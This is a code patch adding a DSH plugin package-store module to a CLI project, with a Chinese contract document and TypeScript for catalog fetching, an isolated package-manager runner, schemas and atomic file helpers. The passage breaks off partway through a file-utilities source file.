@@ -1,0 +1,3505 @@
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/CONTRACT.md b/apps/zcode-cli/packages/adapters/src/dsh-plugins/CONTRACT.md
+new file mode 100644
+index 00000000..d8467613
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/CONTRACT.md
+@@ -0,0 +1,35 @@
++# cli-dsh-packages
++
++负责原始 DSH 包及市场元数据、隔离 staging、不可变 revision、完整性、域信任记录与持久化安装状态。不运行插件；启动成功由原生 runtime owner 另行确认。
++
++- 原始身份、Manifest、Bundle/Profile 顺序、版本和来源必须保留。市场 install 字符串不是 shell 命令入口，verified 标记不是信任。
++- 信任绑定 workspace identity、domain、revision 与完整闭包摘要。下载、信任和运行是不同状态；配置／依赖／代码改变使旧授权失效。
++- 存储目录只由验证过的标识派生，写入使用同目录原子替换。mutation 互斥，失败 staging 不替换 active；不删除其他域或 ZCode 数据。
++- 安装器接受 argv，不接受 shell；禁用 scripts 是默认值。单独授权的安装脚本必须关联精确 revision。
++- 不把敏感环境变量写进元数据。源路径、版本或校验失败必须向调用层冒泡，不以空列表伪装成功。
++- 原生运行时通过公开契约消费已验证的 Profile；本模块没有第二份 Agent/Session 状态。
++
++## 生命周期接口
++
++- `prepare({ source, scope, domainId?, baseBundles?, configPatches? })` 接受字符串或严格 typed source。Git 仅允许完整 commit；HTTPS archive 必须附带 SHA-256/384/512 SRI，下载后先验字节再提交脚本禁用的 pnpm 安装。原始声明和配置保存为 `revision.provenance`，npm 锁定安装后的精确 identity。
++- `configure(domainId, patches, scope)` 从当前 prepared 或 active revision 离线 reflink 复制，失败平台退回独立文件复制，不共享可变 inode。原始 `cordis.patch.yml` 字节不变，额外配置只追加到 `.xbuild-host-overlay.json`；原生 runtime 在原 Profile patches 之后应用该层。新摘要一律重新 awaiting-trust，旧 active revision 不变。
++- `update(domainId, scope, { signal? })` 重用保存的原始来源、baseBundles 与累计 patches，不重新从版本号伪造回滚。被选 revision 在 admission 前变化时拒绝 stale 更新。回滚使用 `readRevision` / `verify` / `activate` 已保存 revision，停止、真实加载和恢复由 controller 负责。
++- `authorize` 必须有显式 `executionMode` 和 filesystem intent。旧缺失 mode 的 grant 不迁移成 unrestricted；本模块只保存 intent，controller 对 unsupported confinement 拒绝启动。`trusted-process` 不是 sandbox。
++- `createDshCatalogStore` 的 load/add/refresh/remove 原子保存原始 JSON、来源 URL 与解析目录。移除目录只删来源记录。controller 负责以 workspace key + remoteSessionId 选择独立 root。
++- `createDshPackageCommand` 只接受 controller 选定的绝对 pinned executable 与 argv prefix，隔离 HOME/tmp、清空 npm 用户配置，只保留显式白名单环境，不继承 PATH、token、NODE_OPTIONS 或包管理器认证。stdout/stderr 和执行时间有界，取消等到子进程退出。
++- 所有持久 domain/revision/grant 使用公开 runtime schema；scope 的 identity 与 remoteSessionId 双向一致，所有代码摘要覆盖任意扩展名、嵌套依赖和 Host overlay。错误通过 `DshPackageError.code` 交付，不让 controller 解析文本。
++
++```text
++controller scoped admission → package store domain lock → immutable candidate
++                                                        ├─ original package bytes + Host overlay
++                                                        ├─ validated metadata + exact digest
++                                                        └─ atomic preparedRevision projection
++controller verified native load → activate stored revision
++```
++
++## 包审查回归边界
++
++- 最终序列化 JSON 与读取使用相同 4MiB 上限；超限必须在原子替换前拒绝，刷新失败保留可读旧目录。revision 与 domain 完整 schema 同样在写入与发布指针前验证。
++- 描述、作者等原始展示字段保留自由文本，不把换行误判为路径或标识符中的控制字符。超宽 JSON 数组先检查节点预算，再逐个入队，schema 返回 invalid 而非抛出 RangeError。
++- peer 从每个实际安装包的目录按 Node resolution 查找，不能从无关嵌套副本拼全局版本表。明确提供的 `runtimeDependencyRoot` 才允许解析已声明的真实 bundled runtime fallback；仅有版本字符串不代表依赖可用。本地目录安装保留原始 optionalDependencies，由固定包管理器决定平台及 optional 行为。
++- HTTPS 使用公开 `@zcode/adapters/http` 端口，public egress 在 DNS 预检与建连时重新校验地址；禁止重定向，继承超时、取消与响应字节上限。默认网络环境不继承凭据或代理。
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog-contract.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog-contract.ts
+new file mode 100644
+index 00000000..ac21a1eb
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog-contract.ts
+@@ -0,0 +1,21 @@
++import type { DshCatalog, DshData } from "./discovery-contract.js";
++
++export interface DshHttpsRequest {
++  request(
++    url: string,
++    options: { signal?: AbortSignal; maxBytes: number; timeoutMs: number },
++  ): Promise<{ bytes: Uint8Array }>;
++}
++
++export interface DshCatalogRecord {
++  catalog: DshCatalog;
++  original: DshData;
++  updatedAt: string;
++}
++
++export interface DshCatalogStore {
++  load(): Promise<DshCatalogRecord[]>;
++  add(url: string, options?: { signal?: AbortSignal }): Promise<DshCatalogRecord>;
++  refresh(catalogId: string, options?: { signal?: AbortSignal }): Promise<DshCatalogRecord>;
++  remove(catalogId: string): Promise<void>;
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog-store.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog-store.ts
+new file mode 100644
+index 00000000..e78d167c
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog-store.ts
+@@ -0,0 +1,89 @@
++import { join, isAbsolute } from "node:path";
++import { readdir, rm } from "node:fs/promises";
++import { z } from "zod";
++import type { DshCatalogRecord, DshCatalogStore, DshHttpsRequest } from "./contract.js";
++import { parseDshCatalog } from "./catalog.js";
++import { DshPackageError } from "./errors.js";
++import { readJson, safeIdentifier, withDirectoryLock, writeJson } from "./files.js";
++import { createDshHttpsRequest, dshPublicHttpsUrl } from "./https.js";
++import { dshDataSchema, parseDshStored } from "./schemas.js";
++
++export interface DshCatalogStoreOptions {
++  root: string;
++  httpsRequest?: DshHttpsRequest;
++}
++const catalogRecordSchema = z.strictObject({
++  original: dshDataSchema,
++  updatedAt: z.iso.datetime(),
++  sourceUrl: z.string().url(),
++  catalogId: z.string().regex(/^dsh-[a-f0-9]{20}$/),
++});
++
++export function createDshCatalogStore(options: DshCatalogStoreOptions): DshCatalogStore {
++  if (!isAbsolute(options.root))
++    throw new DshPackageError("DSH_INVALID_METADATA", "Catalog inventory root must be absolute");
++  const directory = join(options.root, "catalogs");
++  const http = options.httpsRequest ?? createDshHttpsRequest();
++  const path = (id: string) => join(directory, `${safeIdentifier(id, "catalog id")}.json`);
++  async function read(id: string): Promise<DshCatalogRecord> {
++    const stored = parseDshStored(
++      catalogRecordSchema,
++      await readJson(path(id)),
++      "catalog metadata",
++    );
++    const catalog = parseDshCatalog(stored.original, dshPublicHttpsUrl(stored.sourceUrl));
++    if (catalog.id !== id || stored.catalogId !== id)
++      throw new DshPackageError("DSH_INVALID_METADATA", "Catalog identity mismatch");
++    return { catalog, original: stored.original, updatedAt: stored.updatedAt };
++  }
++  async function fetchAndWrite(url: string, signal?: AbortSignal): Promise<DshCatalogRecord> {
++    const sourceUrl = dshPublicHttpsUrl(url);
++    const response = await http.request(sourceUrl, {
++      signal,
++      maxBytes: 4 * 1024 * 1024,
++      timeoutMs: 30000,
++    });
++    if (response.bytes.byteLength > 4 * 1024 * 1024)
++      throw new DshPackageError("DSH_HTTP_FAILED", "Catalog exceeds byte limit");
++    let value: unknown;
++    try {
++      value = JSON.parse(Buffer.from(response.bytes).toString("utf8"));
++    } catch (error) {
++      throw new DshPackageError("DSH_INVALID_METADATA", "Catalog is not valid JSON", {
++        cause: error,
++      });
++    }
++    const original = parseDshStored(dshDataSchema, value, "catalog content");
++    const catalog = parseDshCatalog(original, sourceUrl);
++    const updatedAt = new Date().toISOString();
++    await writeJson(path(catalog.id), { original, updatedAt, sourceUrl, catalogId: catalog.id });
++    return { catalog, original, updatedAt };
++  }
++  return {
++    async load() {
++      let entries: string[];
++      try {
++        entries = await readdir(directory);
++      } catch (error) {
++        if ((error as NodeJS.ErrnoException).code === "ENOENT") return [];
++        throw error;
++      }
++      const records: DshCatalogRecord[] = [];
++      for (const entry of entries.sort()) {
++        if (/^dsh-[a-f0-9]{20}\.json$/.test(entry)) records.push(await read(entry.slice(0, -5)));
++      }
++      return records;
++    },
++    async add(url, input = {}) {
++      return await withDirectoryLock(directory, () => fetchAndWrite(url, input.signal));
++    },
++    async refresh(id, input = {}) {
++      return await withDirectoryLock(directory, async () =>
++        fetchAndWrite((await read(id)).catalog.url, input.signal),
++      );
++    },
++    async remove(id) {
++      await withDirectoryLock(directory, () => rm(path(id)));
++    },
++  };
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog.ts
+new file mode 100644
+index 00000000..4d21084e
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/catalog.ts
+@@ -0,0 +1,109 @@
++import { createHash } from "node:crypto";
++import semver from "semver";
++import type { DshCatalog, DshCatalogEntry, DshPackageSource } from "./contract.js";
++import { objectValue, stringValue } from "./manifest.js";
++import { normalizeDshSource, parseDshSource } from "./source.js";
++
++const MAX_CATALOG_ENTRIES = 50_000;
++
++function sourceOf(row: Record<string, unknown>): DshPackageSource {
++  const npm = stringValue(row.npm) ?? stringValue(row.packageName);
++  if (npm) {
++    const parsed = parseDshSource(npm);
++    const version = stringValue(row.version);
++    return parsed.kind === "npm" && version && semver.valid(version)
++      ? parseDshSource(`${parsed.packageName}@${version}`)
++      : parsed;
++  }
++  if (row.install && typeof row.install === "object") {
++    const install = objectValue(row.install, "install");
++    const spec = stringValue(install.spec);
++    if (spec) {
++      const source = parseDshSource(spec);
++      return source.kind === "https" && stringValue(install.integrity)
++        ? normalizeDshSource({ ...source, integrity: stringValue(install.integrity) })
++        : source;
++    }
++  }
++  if (typeof row.install === "string") {
++    const match =
++      /^dsh\s+plugin\s+(?:--profile\s+[\w-]+\s+)?add\s+(?:"([^"\r\n]+)"|'([^'\r\n]+)'|([^\s]+))\s*$/.exec(
++        row.install,
++      );
++    const spec = match?.[1] ?? match?.[2] ?? match?.[3];
++    if (spec) return parseDshSource(spec);
++    throw new Error("Catalog install text is not a supported package declaration");
++  }
++  const repository = stringValue(row.repository) ?? stringValue(row.url);
++  if (repository) {
++    const source = parseDshSource(repository);
++    return source.kind === "https" && stringValue(row.integrity)
++      ? normalizeDshSource({ ...source, integrity: stringValue(row.integrity) })
++      : source;
++  }
++  throw new Error("Catalog entry has no supported distribution source");
++}
++
++export function parseDshCatalog(value: unknown, sourceUrl: string): DshCatalog {
++  const url = new URL(sourceUrl);
++  if (url.protocol !== "https:" || url.username || url.password || url.hash)
++    throw new Error("Catalog requires a credential-free HTTPS URL");
++  const root = Array.isArray(value) ? { plugins: value } : objectValue(value, "DSH catalog");
++  if (!Array.isArray(root.plugins) || root.plugins.length > MAX_CATALOG_ENTRIES)
++    throw new Error("Invalid or oversized DSH catalog");
++  const id = `dsh-${createHash("sha256").update(url.href).digest("hex").slice(0, 20)}`;
++  const entries: DshCatalogEntry[] = [];
++  const diagnostics: DshCatalog["diagnostics"] = [];
++  const seen = new Set<string>();
++  for (const [index, value] of root.plugins.entries()) {
++    try {
++      const row = objectValue(value, "catalog entry");
++      const source = sourceOf(row);
++      const identity = source.kind === "npm" ? source.packageName : source.spec;
++      if (seen.has(identity)) throw new Error("Duplicate package source identity");
++      const name =
++        stringValue(row.name) ?? (source.kind === "npm" ? source.packageName : stringValue(row.id));
++      if (!name) throw new Error("Catalog entry name is missing");
++      const localized =
++        row.description && typeof row.description === "object" && !Array.isArray(row.description)
++          ? (Object.fromEntries(
++              Object.entries(row.description).filter(([, value]) => typeof value === "string"),
++            ) as Record<string, string>)
++          : undefined;
++      const description =
++        stringValue(row.description) ?? localized?.en ?? localized?.zh ?? localized?.["zh-CN"];
++      const author =
++        stringValue(row.author) ??
++        stringValue(row.owner) ??
++        (row.author && typeof row.author === "object"
++          ? stringValue((row.author as Record<string, unknown>).name)
++          : undefined);
++      const repository = stringValue(row.repository) ?? stringValue(row.url);
++      const capabilities = Array.isArray(row.capabilities)
++        ? row.capabilities.filter(
++            (capability): capability is string => typeof capability === "string",
++          )
++        : [];
++      entries.push({
++        id: `${id}:${createHash("sha256").update(identity).digest("hex").slice(0, 24)}`,
++        name,
++        source,
++        ...(source.kind === "npm" ? { packageName: source.packageName } : {}),
++        ...(description ? { description } : {}),
++        ...(localized ? { descriptionI18n: localized } : {}),
++        ...(stringValue(row.version) ? { version: stringValue(row.version) } : {}),
++        ...(author ? { author } : {}),
++        ...(stringValue(row.license) ? { license: stringValue(row.license) } : {}),
++        ...(repository ? { repository } : {}),
++        ...(stringValue(row.icon) ? { icon: stringValue(row.icon) } : {}),
++        ...(stringValue(row.category) ? { category: stringValue(row.category) } : {}),
++        capabilities,
++        compatibility: "unverified",
++      });
++      seen.add(identity);
++    } catch (error) {
++      diagnostics.push({ index, message: error instanceof Error ? error.message : String(error) });
++    }
++  }
++  return { id, name: stringValue(root.name) ?? url.hostname, url: url.href, entries, diagnostics };
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/command.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/command.ts
+new file mode 100644
+index 00000000..28126b37
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/command.ts
+@@ -0,0 +1,182 @@
++import { spawn } from "node:child_process";
++import { mkdir, writeFile } from "node:fs/promises";
++import { delimiter, dirname, isAbsolute, join } from "node:path";
++import type { DshPackageCommand } from "./contract.js";
++import { DshPackageError } from "./errors.js";
++
++export interface DshPackageCommandOptions {
++  executable: string;
++  prefixArgs: readonly string[];
++  environment?: Readonly<Record<string, string>>;
++  maxOutputBytes?: number;
++  timeoutMs?: number;
++}
++const ENVIRONMENT_KEYS = new Set([
++  "PATH",
++  "SystemRoot",
++  "WINDIR",
++  "LANG",
++  "LC_ALL",
++  "SSL_CERT_FILE",
++  "SSL_CERT_DIR",
++]);
++
++export function createDshPackageCommand(options: DshPackageCommandOptions): DshPackageCommand {
++  if (
++    !isAbsolute(options.executable) ||
++    !Array.isArray(options.prefixArgs) ||
++    options.prefixArgs.some((item) => typeof item !== "string" || item.includes("\0"))
++  ) {
++    throw new DshPackageError(
++      "DSH_COMMAND_INVALID",
++      "Package manager requires an explicit pinned executable and argv prefix",
++    );
++  }
++  const environment: NodeJS.ProcessEnv = {};
++  for (const [key, value] of Object.entries(options.environment ?? {})) {
++    if (
++      !ENVIRONMENT_KEYS.has(key) ||
++      value.includes("\0") ||
++      (key === "PATH" && value.split(delimiter).some((path) => !isAbsolute(path))) ||
++      (["SystemRoot", "WINDIR", "SSL_CERT_FILE", "SSL_CERT_DIR"].includes(key) &&
++        !isAbsolute(value))
++    ) {
++      throw new DshPackageError("DSH_COMMAND_INVALID", "Invalid package manager environment");
++    }
++    environment[key] = value;
++  }
++  const maxOutputBytes = options.maxOutputBytes ?? 1024 * 1024;
++  const timeoutMs = options.timeoutMs ?? 5 * 60 * 1000;
++  if (
++    !Number.isSafeInteger(maxOutputBytes) ||
++    maxOutputBytes < 1 ||
++    !Number.isSafeInteger(timeoutMs) ||
++    timeoutMs < 1
++  ) {
++    throw new DshPackageError("DSH_COMMAND_INVALID", "Invalid package manager limits");
++  }
++  return {
++    async run(args, input) {
++      if (
++        !isAbsolute(input.cwd) ||
++        args.some((arg) => typeof arg !== "string" || arg.includes("\0"))
++      ) {
++        throw new DshPackageError(
++          "DSH_COMMAND_INVALID",
++          "Package manager requires an absolute cwd and string argv",
++        );
++      }
++      if (input.signal?.aborted)
++        throw new DshPackageError("DSH_COMMAND_CANCELLED", "Package manager invocation cancelled");
++      const home = join(dirname(input.cwd), ".package-manager-home");
++      await mkdir(home, { recursive: true });
++      const config = join(home, "empty.npmrc");
++      await writeFile(config, "", { mode: 0o600 });
++      // 父进程可能含模型密钥、NODE_OPTIONS 与 npm token；只显式构造环境，不继承进程凭据。
++      const env = {
++        ...environment,
++        HOME: home,
++        USERPROFILE: home,
++        TMPDIR: home,
++        TMP: home,
++        TEMP: home,
++        npm_config_userconfig: config,
++        npm_config_globalconfig: config,
++        npm_config_ignore_scripts: "true",
++        npm_config_manage_package_manager_versions: "false",
++        CI: "true",
++      };
++      return await new Promise((resolve, reject) => {
++        const child = spawn(options.executable, [...options.prefixArgs, ...args], {
++          cwd: input.cwd,
++          env,
++          shell: false,
++          detached: process.platform !== "win32",
++          windowsHide: true,
++          stdio: ["ignore", "pipe", "pipe"],
++        });
++        const stdout: Buffer[] = [];
++        const stderr: Buffer[] = [];
++        let bytes = 0;
++        let failure: DshPackageError | undefined;
++        let termination: Promise<void> | undefined;
++        const stop = (code: "DSH_COMMAND_CANCELLED" | "DSH_COMMAND_LIMIT", message: string) => {
++          if (failure) return;
++          failure = new DshPackageError(code, message);
++          // 包管理器可派生 Git/解压进程；POSIX 取消整个受控进程组，不能只停最外层留下后台子进程。
++          if (process.platform !== "win32" && child.pid) {
++            try {
++              process.kill(-child.pid, "SIGKILL");
++            } catch {
++              child.kill("SIGKILL");
++            }
++          } else if (child.pid) {
++            const taskkill = join(
++              environment.SystemRoot ?? environment.WINDIR ?? "C:\\Windows",
++              "System32",
++              "taskkill.exe",
++            );
++            termination = new Promise((resolve) => {
++              const killer = spawn(taskkill, ["/PID", String(child.pid), "/T", "/F"], {
++                env,
++                windowsHide: true,
++                shell: false,
++                stdio: "ignore",
++              });
++              const limit = setTimeout(() => {
++                killer.kill();
++                child.kill("SIGKILL");
++              }, 10000);
++              limit.unref();
++              killer.on("error", () => {
++                child.kill("SIGKILL");
++                clearTimeout(limit);
++                resolve();
++              });
++              killer.on("close", (code) => {
++                if (code) child.kill("SIGKILL");
++                clearTimeout(limit);
++                resolve();
++              });
++            });
++          } else child.kill("SIGKILL");
++        };
++        const abort = () => stop("DSH_COMMAND_CANCELLED", "Package manager invocation cancelled");
++        input.signal?.addEventListener("abort", abort, { once: true });
++        if (input.signal?.aborted) abort();
++        const timer = setTimeout(
++          () => stop("DSH_COMMAND_LIMIT", "Package manager exceeded its time limit"),
++          timeoutMs,
++        );
++        timer.unref();
++        const collect = (chunks: Buffer[], chunk: Buffer) => {
++          bytes += chunk.length;
++          if (bytes > maxOutputBytes)
++            stop("DSH_COMMAND_LIMIT", "Package manager exceeded its output limit");
++          else chunks.push(chunk);
++        };
++        child.stdout.on("data", (chunk: Buffer) => collect(stdout, chunk));
++        child.stderr.on("data", (chunk: Buffer) => collect(stderr, chunk));
++        child.on("error", (error) => {
++          failure ??= new DshPackageError(
++            "DSH_COMMAND_INVALID",
++            "Unable to start pinned package manager",
++            { cause: error },
++          );
++        });
++        child.on("close", async (code) => {
++          clearTimeout(timer);
++          input.signal?.removeEventListener("abort", abort);
++          await termination;
++          if (failure) reject(failure);
++          else
++            resolve({
++              exitCode: code ?? 1,
++              stdout: Buffer.concat(stdout).toString("utf8"),
++              stderr: Buffer.concat(stderr).toString("utf8"),
++            });
++        });
++      });
++    },
++  };
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/contract.example.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/contract.example.ts
+new file mode 100644
+index 00000000..490d530a
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/contract.example.ts
+@@ -0,0 +1,39 @@
++import type { DshCatalogStore, DshPackageStore, DshWorkspaceScope } from "./contract.js";
++import { createDshPackageStore, type DshPackageStoreOptions } from "./store.js";
++
++export function createDshStoreWithRuntimeAnchor(
++  options: Omit<DshPackageStoreOptions, "runtimeDependencyRoot">,
++  runtimeDependencyRoot: string,
++) {
++  return createDshPackageStore({
++    ...options,
++    // controller 使用与原生 app-boot installationAnchor 相同目录，不用版本表伪造可用运行库。
++    runtimeDependencyRoot,
++  });
++}
++
++export async function listDshDomains(store: DshPackageStore, scope: DshWorkspaceScope) {
++  return await store.list(scope);
++}
++
++export async function configureDshDomain(
++  store: DshPackageStore,
++  domainId: string,
++  scope: DshWorkspaceScope,
++) {
++  const candidate = await store.configure(
++    domainId,
++    [{ id: "native-plugin", config: { enabled: true } }],
++    scope,
++  );
++  return {
++    revision: candidate.revision,
++    digest: candidate.digest,
++    requiresTrust: candidate.state === "awaiting-trust",
++  };
++}
++
++export async function refreshDshCatalog(store: DshCatalogStore, catalogId: string) {
++  const record = await store.refresh(catalogId);
++  return record.catalog.entries;
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/contract.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/contract.ts
+new file mode 100644
+index 00000000..f37d61b2
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/contract.ts
+@@ -0,0 +1,140 @@
++import type { DshData, DshPackageSource } from "./discovery-contract.js";
++export type {
++  DshData,
++  DshPackageSource,
++  DshCatalogEntry,
++  DshCatalog,
++} from "./discovery-contract.js";
++
++export interface DshPackageManifest {
++  name: string;
++  version: string;
++  description?: string;
++  author?: string;
++  license?: string;
++  repository?: string;
++  homepage?: string;
++  entry?: string;
++  clientEntry?: string;
++  bundlePatches: string[];
++  profileBundles: string[];
++  dependencies: Record<string, string>;
++  peerDependencies: Record<string, string>;
++  engines: Record<string, string>;
++  scripts: Record<string, string>;
++  raw: Record<string, DshData>;
++}
++
++export interface DshWorkspaceScope {
++  workspacePath: string;
++  workspaceIdentity?: string;
++  remoteSessionId?: string;
++}
++
++export interface DshDomainGrant {
++  revision: string;
++  digest: string;
++  nativeCode: true;
++  nativeUi: boolean;
++  executionMode: "trusted-process" | "sandboxed";
++  filesystem: "unrestricted" | "workspace" | "none";
++  network: boolean;
++  subprocess: boolean;
++  installationScripts: string[];
++}
++
++export interface DshPreparedRevision {
++  domainId: string;
++  revision: string;
++  digest: string;
++  workspaceKey: string;
++  scope: DshWorkspaceScope;
++  profileDirectory: string;
++  packageName: string;
++  manifest: DshPackageManifest;
++  source: DshPackageSource;
++  provenance: DshRevisionProvenance;
++  dependencyInventory: Array<{ name: string; version: string; integrity?: string }>;
++  createdAt: string;
++  state: "awaiting-trust" | "trusted";
++  grant?: DshDomainGrant;
++}
++
++export interface DshDomainRecord {
++  domainId: string;
++  workspaceKey: string;
++  scope: DshWorkspaceScope;
++  activeRevision?: string;
++  previousRevision?: string;
++  preparedRevision?: string;
++  enabled: boolean;
++  revisions: string[];
++  updatedAt: string;
++  dataDirectory: string;
++  diagnostic?: string;
++}
++
++export interface DshPackageCommand {
++  run(
++    args: readonly string[],
++    options: { cwd: string; signal?: AbortSignal },
++  ): Promise<{ exitCode: number; stdout: string; stderr: string }>;
++}
++
++export interface DshPrepareInstallation {
++  source: string | DshPackageSource;
++  scope: DshWorkspaceScope;
++  domainId?: string;
++  baseBundles?: string[];
++  configPatches?: DshData[];
++  signal?: AbortSignal;
++}
++
++export interface DshRevisionProvenance {
++  source: DshPackageSource;
++  baseBundles: string[];
++  configPatches: DshData[];
++  configuredFrom?: string;
++}
++
++export interface DshPackageStore {
++  list(scope: DshWorkspaceScope): Promise<DshDomainRecord[]>;
++  prepare(input: DshPrepareInstallation): Promise<DshPreparedRevision>;
++  configure(
++    domainId: string,
++    patches: DshData[],
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision>;
++  update(
++    domainId: string,
++    scope: DshWorkspaceScope,
++    options?: { signal?: AbortSignal },
++  ): Promise<DshPreparedRevision>;
++  readRevision(
++    domainId: string,
++    revision: string,
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision>;
++  authorize(
++    domainId: string,
++    grant: DshDomainGrant,
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision>;
++  verify(
++    domainId: string,
++    revision: string,
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision>;
++  activate(domainId: string, revision: string, scope: DshWorkspaceScope): Promise<DshDomainRecord>;
++  setEnabled(
++    domainId: string,
++    enabled: boolean,
++    scope: DshWorkspaceScope,
++  ): Promise<DshDomainRecord>;
++  uninstall(
++    domainId: string,
++    scope: DshWorkspaceScope,
++    options?: { deleteData?: boolean },
++  ): Promise<void>;
++}
++export type { DshCatalogRecord, DshCatalogStore, DshHttpsRequest } from "./catalog-contract.js";
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/discovery-contract.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/discovery-contract.ts
+new file mode 100644
+index 00000000..25e52cc2
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/discovery-contract.ts
+@@ -0,0 +1,31 @@
++export type DshData = null | boolean | number | string | DshData[] | { [key: string]: DshData };
++export type DshPackageSource =
++  | { kind: "npm"; spec: string; packageName: string }
++  | { kind: "github"; spec: string; repository: string; ref?: string }
++  | { kind: "https"; spec: string; integrity?: string }
++  | { kind: "directory"; spec: string; path: string };
++
++export interface DshCatalogEntry {
++  id: string;
++  name: string;
++  packageName?: string;
++  source: DshPackageSource;
++  description?: string;
++  descriptionI18n?: Record<string, string>;
++  version?: string;
++  author?: string;
++  license?: string;
++  repository?: string;
++  icon?: string;
++  category?: string;
++  capabilities: string[];
++  compatibility: "unverified";
++}
++
++export interface DshCatalog {
++  id: string;
++  name: string;
++  url: string;
++  entries: DshCatalogEntry[];
++  diagnostics: Array<{ index: number; message: string }>;
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/errors.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/errors.ts
+new file mode 100644
+index 00000000..21d3f805
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/errors.ts
+@@ -0,0 +1,27 @@
++export type DshPackageErrorCode =
++  | "DSH_INVALID_SOURCE"
++  | "DSH_MUTABLE_SOURCE"
++  | "DSH_INTEGRITY_REQUIRED"
++  | "DSH_INVALID_METADATA"
++  | "DSH_SCOPE_MISMATCH"
++  | "DSH_REVISION_UNKNOWN"
++  | "DSH_AWAITING_TRUST"
++  | "DSH_INTEGRITY_MISMATCH"
++  | "DSH_LOCKED"
++  | "DSH_INSTALL_FAILED"
++  | "DSH_COMMAND_INVALID"
++  | "DSH_COMMAND_CANCELLED"
++  | "DSH_COMMAND_LIMIT"
++  | "DSH_HTTP_FAILED"
++  | "DSH_DOMAIN_ENABLED";
++
++export class DshPackageError extends Error {
++  constructor(
++    readonly code: DshPackageErrorCode,
++    message: string,
++    options?: ErrorOptions,
++  ) {
++    super(message, options);
++    this.name = "DshPackageError";
++  }
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/files.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/files.ts
+new file mode 100644
+index 00000000..ca8cbff3
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/files.ts
+@@ -0,0 +1,193 @@
++import { createHash, randomUUID } from "node:crypto";
++import { constants, createReadStream } from "node:fs";
++import {
++  chmod,
++  copyFile,
++  lstat,
++  mkdir,
++  open,
++  readdir,
++  readFile,
++  readlink,
++  realpath,
++  rename,
++  rm,
++  stat,
++  symlink,
++  writeFile,
++} from "node:fs/promises";
++import { dirname, isAbsolute, join, relative, resolve, sep } from "node:path";
++import { DshPackageError } from "./errors.js";
++
++const MAX_PACKAGE_FILES = 100_000;
++const MAX_PACKAGE_BYTES = 2 * 1024 * 1024 * 1024;
++const MAX_MANIFEST_BYTES = 4 * 1024 * 1024;
++const LOCK_FILENAME = ".operation-lock";
++
++export function safeIdentifier(value: string, label: string): string {
++  if (!/^[a-z0-9][a-z0-9_-]{0,127}$/i.test(value))
++    throw new DshPackageError("DSH_INVALID_METADATA", `Invalid ${label}`);
++  return value;
++}
++
++export function inside(root: string, child: string): string {
++  const path = resolve(root, child);
++  const difference = relative(resolve(root), path);
++  if (difference === ".." || difference.startsWith(`..${sep}`) || isAbsolute(difference))
++    throw new DshPackageError("DSH_INVALID_METADATA", "Package path escapes its root");
++  return path;
++}
++
++export async function readJson(path: string): Promise<unknown> {
++  const info = await stat(path);
++  if (!info.isFile() || info.size > MAX_MANIFEST_BYTES)
++    throw new DshPackageError("DSH_INVALID_METADATA", "Invalid or oversized package metadata");
++  try {
++    return JSON.parse(await readFile(path, "utf8"));
++  } catch (error) {
++    throw new DshPackageError("DSH_INVALID_METADATA", "Invalid package metadata JSON", {
++      cause: error,
++    });
++  }
++}
++
++export async function writeJson(path: string, value: unknown): Promise<void> {
++  const serialized = JSON.stringify(value, null, 2) + "\n";
++  // 输入紧凑 JSON 合法不代表缩进后的持久化字节仍可读；必须在替换旧记录前使用同一上限。
++  if (Buffer.byteLength(serialized, "utf8") > MAX_MANIFEST_BYTES)
++    throw new DshPackageError("DSH_INVALID_METADATA", "Oversized serialized package metadata");
++  await mkdir(dirname(path), { recursive: true });
++  const temporary = `${path}.${randomUUID()}.tmp`;
++  try {
++    await writeFile(temporary, serialized, { flag: "wx", mode: 0o600 });
++    await rename(temporary, path);
++  } finally {
++    await rm(temporary, { force: true });
++  }
++}
++
++export async function withDirectoryLock<T>(root: string, body: () => Promise<T>): Promise<T> {
++  await mkdir(root, { recursive: true });
++  const path = join(root, LOCK_FILENAME);
++  const handle = await open(path, "wx", 0o600).catch((error: NodeJS.ErrnoException) => {
++    if (error.code === "EEXIST")
++      throw new DshPackageError(
++        "DSH_LOCKED",
++        "Another DSH package operation holds this domain lock",
++        { cause: error },
++      );
++    throw error;
++  });
++  try {
++    await handle.writeFile(
++      JSON.stringify({ pid: process.pid, createdAt: new Date().toISOString() }),
++    );
++    return await body();
++  } finally {
++    await handle.close();
++    await rm(path, { force: true });
++  }
++}
++
++export async function copyPackage(
++  source: string,
++  target: string,
